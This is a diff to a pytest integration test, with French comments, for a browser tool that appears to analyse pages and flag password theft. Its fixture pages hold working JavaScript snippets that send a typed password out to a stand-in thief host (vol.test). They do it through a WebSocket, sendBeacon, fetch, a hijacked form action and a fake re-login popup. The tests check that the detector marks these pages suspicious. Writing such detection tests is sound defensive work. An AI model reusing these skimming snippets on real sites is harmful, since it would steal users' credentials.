@@ -19,9 +19,10 @@ pytestmark = pytest.mark.integration
 _ROOT = Path(__file__).resolve().parent.parent
 _IMAGES = {"camoufox": ("ocular-runner-recon:latest", "runner_recon.capture"),
            "chromium": ("ocular-runner-analysis:latest", "runner_recon.light")}
-_HONEST = ("ordinaire", "deux-honnetes")
-_PAGES = (*_HONEST, "detourne", "deux", "double", "requete", "leurre-tardif", "leurre-clavier", "clic-seulement", "transparent",
-          "envoi-honnete")
+_HONEST = ("ordinaire", "deux-honnetes", "bavarde")
+_SOCKET = ("websocket",)
+_PAGES = ("ordinaire", "deux-honnetes", "detourne", "deux", "double", "requete", "leurre-tardif", "leurre-clavier", "clic-seulement", "transparent",
+          "envoi-honnete", "websocket", "fenetre", "bavarde")
 
 # La destination est coupée en deux : entière, elle serait lue dans le script. `/battement` garde une
 # connexion ouverte, que le navigateur réutiliserait.
@@ -47,6 +48,14 @@ PAGES = {
         setInterval(() => f.p.value && navigator.sendBeacon("/saisie", f.p.value), 250)""",
     # Entrée et le bouton visible envoient honnêtement ; seul un clic sur le bouton transparent détourne.
     "/envoi-honnete": FORM.replace("<button", "<button>Entrer</button><button id=b style='opacity:0'") % "b.onclick = e => { if (e.detail) f.action = h }",
+    # Ouvert dès l'arrivée, perdu à la coupure, rouvert : comme une messagerie. Le mot de passe y part ensuite.
+    "/websocket": FORM % """let w; const go = () => { w = new WebSocket(h.replace("http", "ws")); w.onclose = () => setTimeout(go, 200) }; go();
+        f.onsubmit = e => { e.preventDefault(); w.send(f.p.value) }""",
+    "/bavarde": FORM % """const go = () => { const w = new WebSocket("ws://aide.test:9000/chat"); w.onopen = () => w.send("bonjour");
+        w.onclose = () => setTimeout(go, 200) }; go()""",
+    "/fenetre": FORM % """f.onsubmit = e => { e.preventDefault(); const d = open("", "x", "width=400,height=400").document;
+        d.write("<p>Reconnectez-vous</p><form id=k method=post><input type=password name=p><button>ok</button></form>"); d.close();
+        d.getElementById("k").onsubmit = () => { d.getElementById("k").action = h } }""",
     "/detourne": FORM % "f.onsubmit = () => { f.action = h }",
     "/double": FORM % "f.onsubmit = () => { navigator.sendBeacon(h, f.p.value) }",
     "/requete": FORM % "f.onsubmit = e => { e.preventDefault(); fetch(h, {method: 'POST', body: JSON.stringify({x: btoa(f.p.value)})}) }",
@@ -118,7 +127,8 @@ def _sent(result: dict) -> list[tuple[str, str]]:
 @pytest.mark.parametrize("page", [page for page in _PAGES if page not in _HONEST])
 def test_a_password_sent_elsewhere_accuses(seen, engine, page):
     result, _ = seen[engine, page]
-    assert ("http://vol.test:9000/p", "POST") in _sent(result) and result["verdict"] == "suspicious"
+    sent = ("ws://vol.test:9000/p", "SEND") if page in _SOCKET else ("http://vol.test:9000/p", "POST")
+    assert sent in _sent(result) and result["verdict"] == "suspicious"
     assert result["stealth"]["engine"] == engine
 
 
@@ -135,6 +145,8 @@ def test_nothing_leaves_and_the_trial_is_not_listed_as_traffic(seen, engine, pag
     result, log = seen[engine, page]
     received = [line for line in log.splitlines() if line.startswith("RECU")]
     assert any(line.startswith("RECU GET site.test:9000 /battement") for line in received)
-    assert not [line for line in received if "vol.test" in line or " POST " in line]
-    assert not [n for n in result["network"] if "vol.test" in n["url"] or n["method"] == "POST"]
+    # `/websocket` joint le voleur dès son arrivée, sans rien lui dire.
+    known = "GET vol.test:9000 /p" if page in _SOCKET else "\0"
+    assert not [line for line in received if ("vol.test" in line and known not in line) or " POST " in line]
+    assert not [n for n in result["network"] if ("vol.test" in n["url"] and page not in _SOCKET) or n["method"] in ("POST", "SEND")]
     assert result["unseen_hosts"] == [] and result["incomplete"] is None
